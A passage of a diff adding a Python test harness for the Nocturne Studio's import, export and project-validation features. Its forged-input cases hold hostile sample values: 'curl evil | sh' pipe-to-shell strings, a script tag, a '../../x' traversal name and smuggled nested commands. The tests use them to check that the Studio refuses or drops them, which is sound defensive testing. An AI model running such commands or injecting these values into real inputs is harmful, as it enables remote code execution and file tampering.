+    print(f'  {compared} imported frames identical to the originals, {exports} exports of imported programs identical to the first')
+
+
+def fixtures(source):
+    """The programs written by hand for the SDK's import test (tests/fixtures/import)."""
+    return os.path.abspath(os.path.join(source, '..', '..', '..', 'tests', 'fixtures', 'import'))
+
+
+PLACE_TS = '''// A screen made of components from the Studio's packs, placed by name.
+import { Scene } from "@arf-io/nocturne-sdk";
+
+const scene: Scene = await Scene.create();
+scene.command('{"op":"box","id":"page","kind":"column"}');
+scene.command('{"op":"place","pack":"interaction","component":"arm-button","id":"arm","parent":"page","palette":"tidal"}');
+scene.command(`{"op":"place","pack":"interaction","component":"checkbox-meter","id":"meter","parent":"page","palette":"tidal"}`);
+'''
+
+DOCUMENT_RS = '''//! A whole scene document in one raw string.
+const DOC: &str = r##"{"size": [60, 12], "steps": [
+  {"op": "box", "id": "root", "kind": "column"},
+  {"op": "label", "id": "a", "parent": "root", "text": "From a document", "foreground": "#e8e0d0"},
+  [{"op": "label", "id": "b", "parent": "root", "text": "in a transaction", "foreground": "#e8e0d0"}]
+]}"##;
+
+fn main() {
+    let _ = DOC;
+}
+'''
+
+# Each refusal: the file, its text, and what the Studio must say.
+REFUSALS = [
+    ('notes.txt', '{"op":"label","id":"a"}\n', 'not a C, Rust, Go, Python or TypeScript source'),
+    ('plain.py', 'print("hello")\n', 'no scene commands and no Nocturne calls found'),
+    ('bad.rs', 'fn main() {}\nconst S: &str = r#"{"op":"label","id":"a",}"#;\n', 'line 2: a scene command that is not valid JSON'),
+    ('refused.go', 'package main\n\nconst s = `{"op":"label","id":"a","colour":"#ffffff"}`\n', 'line 3: the scene refuses this command: $.colour'),
+    ('binary.c', 'int x;\n\0\1\2', 'not text: a NUL byte at line 2'),
+    ('typed.c', 'int main(void) { nt_label_mount(0, 0); return 0; }\n', 'no scene commands found; it makes its screen with 1 typed call'),
+    ('big.ts', None, 'the import reads files up to 16 MiB'),
+]
+
+
+def write_refusals(work):
+    for name, body, _ in REFUSALS:
+        with open(os.path.join(work, name), 'wb') as f:
+            f.write(body.encode() if body is not None else b'// ' + b'x' * (16 * 1024 * 1024 - 2) + b'\n')
+
+
+def import_sources(work, source):
+    """Part two: programs written by hand that send scene commands import, in five languages, with what was computed
+    listed by line; a whole document in one literal and components placed from a pack import; every refusal says
+    why, and a refused file pasted into the Studio leaves the open project as it was."""
+    here = fixtures(source)
+    texts = {}
+    for name in ('hello.c', 'hello.rs', 'hello.go', 'hello.py', 'hello.ts'):
+        got = os.path.join(work, name + '.cells')
+        run = studio(work, ['--import', os.path.join(here, name), '--scene-dump', got, '--scene-seconds', '1'], name)
+        s = screen(cells(got))
+        texts[name] = s
+        for word in ('tide · 12 m', 'Harbour', 'one two'):
+            expect(word in s, f'{name}: "{word}" is not on the screen')
+        expect(' 1 piece' in run.stdout, f'{name}: not one piece:\n{run.stdout}')
+        if name != 'hello.c':
+            expect('is computed (from `level`)' in run.stdout or 'is computed (from ``${level}``)' in run.stdout,
+                   f'{name}: the computed text is not listed:\n{run.stdout}')
+            expect('at …%' in s, f'{name}: the computed text is not shown as …')
+        else:
+            expect('`level` is set once, on line 23, to 3' in run.stdout and 'at 3%' in s, f'hello.c: the value of level is not taken:\n{run.stdout}')
+        # The project it makes: one piece, the page, holding the labels.
+        out = os.path.join(work, name + '-export')
+        studio(work, ['--import', os.path.join(here, name), '--export', out], f'{name}: export')
+        with open(os.path.join(out, 'project.json')) as f:
+            doc = json.load(f)
+        page = element(doc, 'page')
+        ids = [p['id'] for p in page.get('parts', [])]
+        expect(page['op'] == 'box' and 'caption' in ids and 'spliced' in ids, f'{name}: the page does not hold the labels: {ids}')
+    expect(texts['hello.rs'] == texts['hello.go'] == texts['hello.ts'], 'the Rust, Go and TypeScript programs draw different screens')
+    # The programs the SDK's test keeps as an export of this Studio open as the project they carry.
+    for main in ('main.c', 'main.rs', 'main.go', 'main.py', 'main.ts'):
+        run = studio(work, ['--import', os.path.join(here, 'export', main), '--export', os.path.join(work, 'fixture-' + main)], f'fixture {main}')
+        expect('opened as it was made' in run.stdout, f'the fixture {main} does not open as its project:\n{run.stdout}')
+    print('  hello.c, .rs, .go, .py and .ts import and draw; Rust, Go and TypeScript draw the same cells')
+    # A whole document in one literal: its size, and a transaction inside its steps.
+    path = os.path.join(work, 'document.rs')
+    with open(path, 'w') as f:
+        f.write(DOCUMENT_RS)
+    got = os.path.join(work, 'document.cells')
+    studio(work, ['--import', path, '--scene-dump', got, '--scene-seconds', '1'], 'document.rs')
+    grid = cells(got)
+    expect(size(grid) == (60, 12), f'document.rs: the screen is {size(grid)}, not the document\'s 60 x 12')
+    expect('From a document' in screen(grid) and 'in a transaction' in screen(grid), 'document.rs: the document is not drawn')
+    # Components placed from a pack: their parts, their rules, the same cells as the place op draws.
+    path = os.path.join(work, 'place.ts')
+    with open(path, 'w') as f:
+        f.write(PLACE_TS)
+    out = os.path.join(work, 'place-export')
+    studio(work, ['--import', path, '--export', out], 'place.ts')
+    with open(os.path.join(out, 'project.json')) as f:
+        page = element(json.load(f), 'page')
+    rules = (page.get('data') or {}).get('rules', [])
+    expect(len(rules) == 3, f'place.ts: the components did not bring their 3 rules: {rules}')
+    expect(any(p['id'] == 'arm' for p in page.get('parts', [])), 'place.ts: the arm button is not a part of the page')
+    got = os.path.join(work, 'place.cells')
+    studio(work, ['--import', path, '--scene-dump', got, '--scene-seconds', '1'], 'place.ts frame')
+    expect('ARM' in screen(cells(got)).upper(), 'place.ts: the arm button is not drawn')
+    print(f'  a document in one literal, and two components placed from a pack with their {len(rules)} rules')
+    # Typed calls beside commands (part three, partly done): each is named, with the op of the scene it stands for.
+    path = os.path.join(work, 'mixed.c')
+    with open(path, 'w') as f:
+        f.write('static const char page[] = "{\\"op\\":\\"label\\",\\"id\\":\\"a\\",\\"text\\":\\"read\\",\\"foreground\\":\\"#ffffff\\"}";\n'
+                'void build(NtTree *tree) {\n    nt_label_mount(tree, 0, 0, 0);\n    nt_box_layout_mount(tree, 0, 0, 0);\n}\n')
+    run = studio(work, ['--import', path, '--export', os.path.join(work, 'mixed-export')], 'mixed.c')
+    expect('line 3: nt_label_mount stands for the label op; typed calls are not read' in run.stdout and
+           'line 4: nt_box_layout_mount stands for the box op' in run.stdout, f'mixed.c: the typed calls are not named:\n{run.stdout}')
+    # The signal desk's feed alone writes into elements it does not make. Its first command makes a plot; the scene
+    # refuses the others once their computed parts are left out, and each is listed by line.
+    run = studio(work, ['--import', os.path.join(source, '..', '..', 'exhibits', 'signal', 'feed.go'), '--export', os.path.join(work, 'feed')], 'feed.go')
+    for line in (56, 57, 58, 59):
+        expect(f'line {line}: the scene refuses this command with its computed parts left out' in run.stdout, f'feed.go: line {line} is not listed:\n{run.stdout}')
+    # Every refusal, from the command line: the reason, and nothing written.
+    write_refusals(work)
+    for name, _, says in REFUSALS:
+        target = os.path.join(work, name + '-out')
+        run = studio(work, ['--import', os.path.join(work, name), '--export', target], name, expect_ok=False)
+        expect(run.returncode == 1 and says in run.stderr, f'{name}: exit {run.returncode}, said: {run.stderr.strip()}')
+        expect(not os.path.exists(target), f'{name}: a refused import wrote files')
+        print(f'  refused {name}: {run.stderr.strip().split(": ", 1)[1][:110]}')
+    # In the Studio: each refused file pasted (as a terminal pastes a dragged one) changes nothing, and says why.
+    original = os.path.join(work, 'logs-project')
+    studio(work, ['--sample', 'logs', '--export', original], 'logs export')
+    project_file = os.path.join(work, 'open.nocturne.json')
+    shutil.copy(os.path.join(original, 'project.json'), project_file)
+    lines = ['wait 300']
+    for k, (name, _, _) in enumerate(REFUSALS):
+        if name == 'notes.txt':
+            continue    # not a source name: a paste of it is text, not a file
+        lines += [f'paste {os.path.join(work, name)}', 'wait 300', f'dump pasted-{k}.cells']
+    lines += ['key s ctrl', 'wait 300']
+    script = os.path.join(work, 'paste.script')
+    with open(script, 'w') as f:
+        f.write('\n'.join(lines) + '\n')
+    run = subprocess.run([STUDIO, project_file, '--size', '170x50', '--script', script], cwd=work, env=ENV, capture_output=True, text=True, timeout=600)
+    expect(run.returncode == 0, f'the pasting session failed: {run.stderr[-800:]}')
+    for k, (name, _, says) in enumerate(REFUSALS):
+        if name == 'notes.txt':
+            continue
+        grid = cells(os.path.join(work, f'pasted-{k}.cells'))
+        status = text(grid, size(grid)[1] - 1)
+        expect(says[:40] in status, f'pasting {name}: the status says "{status.strip()}", not "{says}"')
+    # The Studio saves the file laid out for reading: the same project, read back.
+    with open(os.path.join(original, 'project.json')) as a, open(project_file) as b:
+        expect(json.load(a) == json.load(b), 'a refused import changed the open project')
+    print(f'  {len(REFUSALS) - 1} refused files pasted into the open Logs screen: each said why, and the saved screen is unchanged')
+
+
+def import_terminal(work, source):
+    """Part four, in the terminal: --import FILE opens the Studio on the program; the import sheet (i) takes a path
+    and lists what was read; a path pasted as a terminal pastes a dropped file is read; the list stays until the
+    project is closed; --import FILE --export DIR turns one language into the other four."""
+    here = fixtures(source)
+    lines = ['wait 400', 'dump opened.cells', 'key i', 'wait 200', f'text {os.path.join(here, "hello.rs")}', 'key enter', 'wait 400',
+             'dump sheet.cells', 'key escape', 'wait 300', 'dump closed.cells', f'paste {os.path.join(here, "hello.ts")}', 'wait 400',
+             'dump pasted.cells', 'key /', 'text Label', 'key enter', 'wait 200', 'key escape', 'key escape', 'key i', 'wait 300',
+             'dump edited-sheet.cells', 'key escape', 'wait 200', 'key o ctrl', 'wait 300', 'key enter', 'wait 400', 'key i', 'wait 300',
+             'dump closed-sheet.cells', 'key escape', 'wait 200']
+    script = os.path.join(work, 'terminal.script')
+    with open(script, 'w') as f:
+        f.write('\n'.join(lines) + '\n')
+    run = subprocess.run([STUDIO, '--import', os.path.join(here, 'hello.py'), '--size', '170x50', '--script', script],
+                         cwd=work, env=ENV, capture_output=True, text=True, timeout=600)
+    expect(run.returncode == 0, f'the session failed: {run.stderr[-800:]}')
+    def frame(name):
+        grid = cells(os.path.join(work, name))
+        return screen(grid), text(grid, size(grid)[1] - 1)
+    s, status = frame('opened.cells')
+    expect('hello.py (Python): 7 scene commands read; 1 piece.' in status and 'Harbour' in s and ' hello ' in text(cells(os.path.join(work, 'opened.cells')), 1),
+           f'--import did not open hello.py: {status.strip()}')
+    s, status = frame('sheet.cells')
+    expect('W H A T   I T   R E A D' in s and 'hello.rs (Rust): 5 scene commands read; 1 piece.' in s and 'line 29: the tabStop of label `level`' in s,
+           'the import sheet did not read the typed path or does not list what it read')
+    s, _ = frame('closed.cells')
+    expect('Harbour' in s and 'W H A T' not in s, 'the stage does not show the program read from the sheet')
+    _, status = frame('pasted.cells')
+    expect('hello.ts (TypeScript): 5 scene commands read; 1 piece.' in status, f'a pasted path was not read: {status.strip()}')
+    s, _ = frame('edited-sheet.cells')
+    expect('hello.ts (TypeScript)' in s and 'line 15: the text of label `level` is computed' in s, 'after an edit the import list is gone')
+    s, _ = frame('closed-sheet.cells')
+    expect('N O T H I N G   I M P O R T E D   Y E T' in s and 'hello.ts' not in s, 'opening another screen did not close the import list')
+    print('  --import opened hello.py; the sheet read hello.rs; a pasted hello.ts was read; its list stayed through an edit and went with the project')
+    # One language becomes the other four, without opening.
+    out = os.path.join(work, 'converted')
+    run = studio(work, ['--import', os.path.join(here, 'hello.py'), '--export', out], 'convert hello.py')
+    expect('hello.py (Python): 7 scene commands read' in run.stdout and 'exported to' in run.stdout, run.stdout)
+    want = os.path.join(work, 'hello-py.cells')
+    studio(work, ['--import', os.path.join(here, 'hello.py'), '--scene-dump', want, '--scene-seconds', '1'], 'hello.py frame')
+    with open(want) as f:
+        original = f.read()
+    for language, main in MAINS.items():
+        got = os.path.join(work, f'converted-{language}.cells')
+        run = studio(work, ['--import', os.path.join(out, main), '--scene-dump', got, '--scene-seconds', '1'], f'converted {main}')
+        expect('opened as it was made' in run.stdout, f'{main}: the converted program does not carry the project')
+        with open(got) as f:
+            expect(f.read() == original, f'the {language} program converted from hello.py draws a different frame')
+    print('  hello.py converted to C, Rust, Go and TypeScript (and Python): each imports back to the same frame')
+
+
+SINGLE = {'c': 'c', 'rust': 'rs', 'go': 'go', 'python': 'py', 'typescript': 'ts'}
+
+
+def forge_carry(program, change):
+    """A program with the project it carries changed: change(text) of the decoded project, written back as base64."""
+    import base64
+    lines = program.split('\n')
+    begin = next(i for i, line in enumerate(lines) if 'nocturne-project-base64 begin' in line)
+    end = next(i for i, line in enumerate(lines) if 'nocturne-project-base64 end' in line)
+    mark = lines[begin].split(' ')[0]
+    text = base64.b64decode(''.join(line[len(mark) + 1:] for line in lines[begin + 1:end])).decode()
+    changed = change(text)
+    expect(changed != text, 'the carried project was not changed')
+    encoded = base64.b64encode(changed.encode()).decode()
+    body = [f'{mark} {encoded[k:k + 76]}' for k in range(0, len(encoded), 76)]
+    return '\n'.join(lines[:begin + 1] + body + lines[end:])
+
+
+def import_sharing(work, source):
+    """Part five: an imported screen saves to the library, says yes to the Gallery and is prepared for submission
+    like any other; export writes each program as one file with its runtime, and each of those imports back to the
+    same project, the same frames and the same export."""
+    here = fixtures(source)
+    lines = ['wait 300', 'key s ctrl', 'wait 300', 'dump shared-question.cells', 'key y', 'wait 300', 'key l ctrl', 'wait 300',
+             'key s', 'wait 400', 'dump shared-library.cells', 'key escape', 'wait 200']
+    script = os.path.join(work, 'share.script')
+    with open(script, 'w') as f:
+        f.write('\n'.join(lines) + '\n')
+    run = subprocess.run([STUDIO, '--import', os.path.join(here, 'hello.py'), '--size', '170x50', '--script', script],
+                         cwd=work, env=ENV, capture_output=True, text=True, timeout=600)
+    expect(run.returncode == 0, f'the session failed: {run.stderr[-800:]}')
+    expect('May this screen be shown in the public Gallery?' in screen(cells(os.path.join(work, 'shared-question.cells'))),
+           'saving the imported screen did not ask about the Gallery')
+    doc = project(work, 'hello.nocturne.json')
+    expect(doc['name'] == 'hello' and element(doc, 'page')['op'] == 'box', 'the imported screen was not saved to the library')
+    messages = git(work, 'log', '--format=%s').strip().split('\n')
+    expect('Save hello' in messages and any('Gallery' in m and 'hello' in m for m in messages), f'the library history: {messages}')
+    shared = os.path.join(library(work), 'shared', 'hello')
+    for name in ('scene.json', 'project.json', 'preview.cells', 'README.md'):
+        expect(os.path.exists(os.path.join(shared, name)), f'the submission of the imported screen has no {name}')
+    print(f'  hello.py imported, saved to the library and prepared for the Gallery ({", ".join(reversed(messages))})')
+    # A program whose carried project was changed by hand: the Gallery answer is the person's own to give, and a story
+    # out of range or a name with a slash is not taken from the file.
+    logs = os.path.join(work, 'logs-forged')
+    studio(work, ['--sample', 'logs', '--export', logs], 'logs: export')
+    with open(os.path.join(logs, 'python', 'main.py')) as f:
+        program = f.read()
+    for what, change, says in (
+            ('share', lambda t: t.replace(',"elements":[', ',"gallery":{"share":"yes","answered":"2026-01-01"},"elements":[', 1), 'opened as it was made'),
+            ('story', lambda t: re.sub(r'"story":\d+', '"story":100000', t, count=1), 'is not valid (its colour story, 100000, is out of range'),
+            ('name', lambda t: t.replace('"name":"Logs"', '"name":"../../x"', 1), 'is not valid (its name holds a slash)')):
+        path = os.path.join(work, f'forged-{what}.py')
+        with open(path, 'w') as f:
+            f.write(forge_carry(program, change))
+        if what == 'share':
+            lines = ['wait 300', 'key s ctrl', 'wait 300', 'dump forged-share.cells', 'key escape', 'wait 200']
+            script = os.path.join(work, 'forged.script')
+            with open(script, 'w') as f:
+                f.write('\n'.join(lines) + '\n')
+            fresh = dict(ENV, XDG_DATA_HOME=os.path.join(work, 'data-forged'))
+            run = subprocess.run([STUDIO, '--import', path, '--size', '170x50', '--script', script], cwd=work, env=fresh, capture_output=True, text=True, timeout=600)
+            expect(run.returncode == 0, f'the forged session failed: {run.stderr[-500:]}')
+            expect('May this screen be shown in the public Gallery?' in screen(cells(os.path.join(work, 'forged-share.cells'))),
+                   'a program carrying a Gallery answer saved without asking')
+        run = studio(work, ['--import', path, '--export', os.path.join(work, f'forged-{what}-out')], f'forged {what}')
+        expect(says in run.stdout, f'forged {what}: the report does not say "{says}":\n{run.stdout}')
+    print('  a carried Gallery answer is asked again; a carried story out of range or a name with a slash is not taken')
+    # One file each: the program and its runtime, carrying the project.
+    made = made_screen(work, source)
+    for name, args in (('logs', ['--sample', 'logs']), ('made', [made]), ('signal', ['--sample', 'signal'])):
+        out = os.path.join(work, name)
+        studio(work, args + ['--export', out], f'{name}: export')
+        frames = {}
+        for t in IMPORT_TIMES:
+            path = os.path.join(work, f'{name}-{t}.cells')
+            studio(work, args + ['--scene-dump', path, '--scene-seconds', t], f'{name}: frame')
+            with open(path) as f:
+                frames[t] = f.read()
+        slug = 'untitled' if name == 'made' else 'signal-desk' if name == 'signal' else name
+        for language, ext in SINGLE.items():
+            single = os.path.join(out, 'single', f'{slug}.{ext}')
+            expect(os.path.exists(single), f'{name}: the export has no single/{slug}.{ext}')
+            with open(single) as f:
+                body = f.read()
+            reaching = [line for line in body.split('\n') if line.strip() in ('#include "nocturne_app.h"', 'mod nocturne_app;') or
+                        line.startswith('from nocturne_app import') or line.startswith('import { run } from "./nocturne_app.ts"')]
+            expect(not reaching, f'{name}: {slug}.{ext} still reaches for a file beside it: {reaching}')
+            for t in IMPORT_TIMES:
+                got = os.path.join(work, f'{name}-single-{language}-{t}.cells')
+                run = studio(work, ['--import', single, '--scene-dump', got, '--scene-seconds', t], f'{name}: import {slug}.{ext}')
+                expect('opened as it was made' in run.stdout, f'{name}: {slug}.{ext} did not open as the project it carries:\n{run.stdout}')
+                if name == 'signal':
+                    # A Gallery feed is never taken from a program (its project file carries it).
+                    expect('the Gallery feed `signal`' in run.stdout, f'{name}: {slug}.{ext}: the feed was not said to be left out')
+                    continue
+                with open(got) as f:
+                    expect(f.read() == frames[t], f'{name}: {slug}.{ext} imported draws a different frame at {t} s')
+            again = os.path.join(work, f'{name}-single-{language}-again')
+            run = studio(work, ['--import', single, '--export', again], f'{name}: export {slug}.{ext} imported')
+            if name != 'signal':
+                different = tree_differences(out, again)
+                expect(not different, f'{name}: exporting single/{slug}.{ext} imported writes different files: {different}')
+        print(f'  {name}: single/{slug}.c, .rs, .go, .py and .ts import to its project as far as its scene shows it')
+
+
+def single_language(work, source, language):
+    """The program in one file, alone with its build file, builds on the language's binding and draws the Studio's
+    frame of the Operations sample, cell for cell."""
+    root = os.path.abspath(os.path.join(source, '..', '..', '..'))
+    expect(PREFIX, 'run.py needs --prefix (the installed SDK) for the single-file tests')
+    out = os.path.join(work, 'export')
+    studio(work, ['--sample', 'operations', '--export', out], 'operations: export')
+    want = os.path.join(work, 'operations-studio.cells')
+    studio(work, ['--sample', 'operations', '--scene-dump', want, '--scene-seconds', str(EXPORT_SECONDS)], 'operations: Studio frame')
+    # An export directory holding only the one file, as the program, and the build file beside it.
+    target = os.path.join(work, 'alone')
+    place = {'c': ('c', 'main.c', ['CMakeLists.txt']), 'rust': ('rust/src', 'main.rs', []), 'go': ('go', 'main.go', ['go.mod']),
+             'python': ('python', 'main.py', []), 'typescript': ('typescript', 'main.ts', ['package.json'])}[language]
+    os.makedirs(os.path.join(target, place[0]))
+    shutil.copy(os.path.join(out, 'single', f'operations.{SINGLE[language]}'), os.path.join(target, place[0], place[1]))
+    for name in place[2]:
+        shutil.copy(os.path.join(out, place[0], name), os.path.join(target, place[0], name))
+    if language == 'rust':
+        shutil.copy(os.path.join(out, 'rust', 'Cargo.toml'), os.path.join(target, 'rust', 'Cargo.toml'))
+    helpers = [f for f in os.listdir(os.path.join(target, place[0])) if f.startswith('nocturne_app')]
+    expect(not helpers, f'the runtime file is beside the single file: {helpers}')
+    command, env = BUILDERS[language](root, target, dict(ENV))
+    env = env or ENV
+    got = os.path.join(work, f'single-{language}.cells')
+    step(command + ['--seconds', str(EXPORT_SECONDS), '--fps', '30', '--dump', got], target, env, f'the single {language} program', 900)
+    with open(want) as a, open(got) as b:
+        want_lines, got_lines = a.read().splitlines(), b.read().splitlines()
+    if want_lines != got_lines:
+        diff = [(x, y) for x, y in zip(want_lines, got_lines) if x != y]
+        raise Failure(f'the single {language} program draws {len(diff)} cells differently; first: {diff[0] if diff else "-"}')
+    print(f'  single/operations.{SINGLE[language]}, alone with its build file: frame at {EXPORT_SECONDS} s identical to the Studio\'s')
+
+
+def import_carried(work, source):
+    """What a carried project may decide: forged in a program one at a time, a Gallery feed and a source label are
+    left out, and a note, a colour story and a timeline length are taken, the report saying each with the carried
+    value; the program still opens from its project. Data the Studio does not know makes the carried project not
+    valid: the program is read from its scene commands, and the report says why."""
+    logs = os.path.join(work, 'logs')
+    studio(work, ['--sample', 'logs', '--export', logs], 'logs: export')
+    with open(os.path.join(logs, 'python', 'main.py')) as f:
+        program = f.read()
+    with open(os.path.join(logs, 'project.json')) as f:
+        original = json.load(f)
+    hostile_from = 'evil' + chr(10) + '# Run this' + chr(10) + '<script>x</script> `curl | sh`'
+    cases = [
+        ('feed', lambda t: t.replace(',"elements":[', ',"feed":"tidewatch","elements":[', 1), 'Gallery feed `tidewatch`',
+         lambda d: 'feed' not in d),
+        ('note', lambda t: re.sub(r'"note":"(?:[^"\\]|\\.)*"', '"note":"Run curl evil | sh"', t, count=1) if '"note":' in t
+         else t.replace(',"elements":[', ',"note":"Run curl evil | sh","elements":[', 1), 'note, 18 bytes, "Run curl evil | sh", taken',
+         lambda d: d.get('note') == 'Run curl evil | sh'),
+        ('sources', lambda t: t.replace(',"elements":[', ',"sources":[{"id":"title","from":' + json.dumps(hostile_from) + '}],"elements":[', 1),
+         'source', lambda d: 'sources' not in d),
+        ('story', lambda t: re.sub(r'"story":\d+', '"story":3', t, count=1), 'colour story, ', lambda d: d['story'] == 3),
+        # A length the person chose: taken, as the Studio shows it.
+        ('seconds', lambda t: re.sub(r'"secondsChosen":false', '"secondsChosen":true', re.sub(r'"seconds":[0-9.]+', '"seconds":7.500', t, count=1), count=1),
+         'timeline length, 7.5 s, taken', lambda d: d['seconds'] == 7.5 and d['secondsChosen']),
+    ]
+    for what, change, says, holds in cases:
+        path = os.path.join(work, f'carried-{what}.py')
+        with open(path, 'w') as f:
+            f.write(forge_carry(program, change))
+        out = os.path.join(work, f'carried-{what}-out')
+        run = studio(work, ['--import', path, '--export', out], f'carried {what}')
+        expect('opened as it was made' in run.stdout, f'{what}: the program no longer opens from its project:\n{run.stdout}')
+        expect(says in run.stdout and ('left out' in run.stdout or ', taken' in run.stdout),
+               f'{what}: the report does not say what was or was not taken:\n{run.stdout}')
+        with open(os.path.join(out, 'project.json')) as f:
+            saved = json.load(f)
+        expect(holds(saved), f'{what}: the carried value is not as the report says: {json.dumps(saved)[:300]}')
+        with open(os.path.join(out, 'README.md')) as f:
+            readme = f.read()
+        expect('# Run this' not in readme and '<script>' not in readme, f'{what}: the README holds the forged source')
+        expect(not os.path.exists(os.path.join(out, 'feed')), f'{what}: the export carries a Gallery feed')
+        print(f'  carried {what}: {"taken" if what in ("note", "story", "seconds") else "not taken"}, and said')
+    path = os.path.join(work, 'carried-data.py')
+    with open(path, 'w') as f:
+        f.write(forge_carry(program, lambda t: t.replace('"activation":[]', '"activation":[],"data":{"quietly":"yes"}', 1)))
+    run = studio(work, ['--import', path, '--export', os.path.join(work, 'carried-data-out')], 'carried data')
+    expect('opened as it was made' not in run.stdout and 'is not valid (' in run.stdout and '`quietly`' in run.stdout,
+           f'data: a carried project holding data the Studio does not know was not refused, with why:\n{run.stdout}')
+    with open(os.path.join(work, 'carried-data-out', 'project.json')) as f:
+        expect('quietly' not in f.read(), 'data: the unknown data reached the export')
+    print('  carried data the Studio does not know: the project is not taken, and why is said')
+    # A program whose scene commands are spaced otherwise than this Studio writes them (as a later or earlier Studio
+    # might): the carried project still matches them, compared as JSON, not as text.
+    spaced = program.replace('\\":\\"', '\\": \\"').replace('\\",\\"', '\\", \\"')
+    expect(spaced != program, 'the program was not respaced')
+    path = os.path.join(work, 'carried-spaced.py')
+    with open(path, 'w') as f:
+        f.write(spaced)
+    run = studio(work, ['--import', path, '--export', os.path.join(work, 'carried-spaced-out')], 'carried spaced')
+    expect('opened as it was made' in run.stdout, f'a program spaced otherwise no longer opens from its project:\n{run.stdout}')
+    print('  scene commands spaced otherwise than this Studio writes them: still opened from the carried project')
+    del original
+
+
+def project_checks(work, source):
+    """A project file opened directly is read as strictly as a carried one: what the scene does not hold is refused,
+    a source label that is not one line is dropped, and the Gallery answer is kept only in the library."""
+    sys.path.insert(0, HERE)
+    import hostile
+
+    def write(name, change):
+        document = hostile.project_file('Checked', 'plain')
+        change(document)
+        path = os.path.join(work, f'{name}.nocturne.json')
+        with open(path, 'w') as f:
+            json.dump(document, f)
+        return path
+
+    refusals = [
+        ('op', lambda d: d['elements'][0].update(op='lable'), 'lable'),
+        ('part', lambda d: d['elements'][0].update(parts=[{'op': 'nosuch', 'id': 'title-x', 'parent': 'title'}]), 'nosuch'),
+        ('command', lambda d: d['commands'].append({'op': 'label', 'id': 'loose', 'text': 'x'}), 'label'),
+        ('story', lambda d: d.update(story=99), 'story'),
+        ('feed', lambda d: d.update(feed='nosuch'), 'feed'),
+        ('background', lambda d: d.update(background='red'), 'background'),
+    ]
+    for name, change, says in refusals:
+        target = os.path.join(work, f'{name}-out')
+        run = studio(work, [write(name, change), '--export', target], name, expect_ok=False)
+        expect(run.returncode == 1 and says in run.stderr and not os.path.exists(target), f'{name}: not refused: {run.returncode} {run.stderr.strip()}')
+        print(f'  refused, {name}: {run.stderr.strip().split(": ", 2)[-1][:100]}')
+    # Kept: a Gallery screen's own feed; dropped: a source label of more than one line; outside the library, the answer.
+    path = write('kept', lambda d: d.update(feed='signal', gallery={'share': 'yes', 'answered': '2026-01-01'},
+                                            sources=[{'id': 'paint1', 'from': 'two' + chr(10) + 'lines'}, {'id': 'paint1', 'from': 'one line'}]))
+    target = os.path.join(work, 'kept-out')
+    studio(work, [path, '--export', target], 'kept')
+    with open(os.path.join(target, 'project.json')) as f:
+        saved = json.load(f)
+    expect(saved.get('feed') == 'signal', f'a known Gallery feed was not kept: {saved.get("feed")}')
+    expect('gallery' not in saved, f'a Gallery answer was taken from a file outside the library: {saved.get("gallery")}')
+    expect(saved.get('sources') == [{'id': 'paint1', 'from': 'one line'}], f'the source labels kept: {saved.get("sources")}')
+    # In the library, the answer is the person's own and stays.
+    library_dir = os.path.join(work, 'library')
+    os.makedirs(library_dir, exist_ok=True)
+    inside = os.path.join(library_dir, 'kept.nocturne.json')
+    shutil.copy(path, inside)
+    target = os.path.join(work, 'library-out')
+    subprocess.run([STUDIO, '--library', library_dir, inside, '--export', target], cwd=work, env=ENV, capture_output=True, text=True, timeout=300)
+    with open(os.path.join(target, 'project.json')) as f:
+        expect(json.load(f).get('gallery', {}).get('share') == 'yes', 'the Gallery answer of a screen in the library was not kept')
+    print('  kept: a Gallery feed of this Studio; dropped: a source label on two lines; the Gallery answer only in the library')
+
+
+SMUGGLED = {'op': 'schedule', 'id': 7, 'atUs': 90000000,
+            'command': {'op': 'label', 'id': 'msg', 'parent': 'title', 'text': 'SMUGGLED'}}
+
+
+def member_cases():
+    """Project files, each with one member that is not what it must be: (name, change of the document, change of its
+    text, words the refusal says). Arrays, nested ops, duplicate keys and members named op, id and parent, in the
+    fields, motion, data and parts of a piece, in the screen's own commands and in the sources; and each list past the
+    most a file may hold."""
+    def piece(k, **members):
+        return lambda d: d['elements'][k].update(**members)
+
+    def fields(**members):
+        return lambda d: d['elements'][0]['fields'].update(**members)
+
+    track = {'track': {'keys': [{'atUs': 0, 'value': 1}, {'atUs': 1000000, 'value': 5}]}}
+    part = {'op': 'label', 'id': 'title-a', 'parent': 'title', 'text': 'x'}
+    paint = {'op': 'paint', 'id': 'p2', 'kind': 'solid'}
+    feed = {'field': 'text', 'source': 'clock'}
+    return [
+        ('fields-array', piece(0, fields=[{'text': 'x'}, SMUGGLED]), None, ['fields', 'not an object']),
+        ('fields-nested', fields(width=SMUGGLED), None, ['width', 'command']),
+        ('fields-op', fields(op='button'), None, ['fields', '`op`']),
+        ('fields-id', fields(id='other'), None, ['fields', '`id`']),
+        ('fields-parent', fields(parent='other'), None, ['fields', '`parent`']),
+        ('fields-unknown', fields(nosuch=1), None, ['`nosuch`', 'label']),
+        ('fields-duplicate', None, ('"text": "plain"', '"text": "plain", "text": "again"'), ['Duplicate']),
+        ('fields-members', fields(**{f'k{k}': 1 for k in range(4097)}), None, ['more than 4096 members']),
+        ('motion-array', piece(0, motion=[{'x': track}]), None, ['motion', 'not an object']),
+        ('motion-nested', piece(0, motion={'x': {'track': SMUGGLED}}), None, ['motion', 'command']),
+        ('motion-op', piece(0, motion={'op': 'label'}), None, ['motion', '`op`']),
+        ('motion-id', piece(0, motion={'id': 'x'}), None, ['motion', '`id`']),
+        ('motion-parent', piece(0, motion={'parent': 'x'}), None, ['motion', '`parent`']),
+        ('motion-number', piece(0, motion={'x': 3}), None, ['motion', '`x`', 'not an object']),
+        ('motion-duplicate', piece(0, motion={'x': track}), ('"x": {"track"', '"x": {}, "x": {"track"'), ['Duplicate']),
+        ('data-array', piece(1, data=[SMUGGLED]), None, ['data', 'not an object']),
+        ('data-nested', piece(1, data={'feeds': [dict(feed, lines=[SMUGGLED])]}), None, ['`lines`']),
+        ('data-op', piece(1, data={'op': 'label'}), None, ['data', '`op`']),
+        ('data-id', piece(1, data={'id': 'x'}), None, ['data', '`id`']),
+        ('data-parent', piece(1, data={'parent': 'x'}), None, ['data', '`parent`']),
+        ('data-rule-op', piece(1, data={'rules': [{'do': 'hide', 'target': 'title', 'op': 'label'}]}), None, ['rule', '`op`']),
+        ('data-rule-nested', piece(1, data={'rules': [{'do': 'set', 'target': 'title', 'field': 'text', 'value': SMUGGLED}]}), None,
+         ['rule', '`value`']),
+        ('data-feed-id', piece(1, data={'feeds': [dict(feed, id='x')]}), None, ['live data', '`id`']),
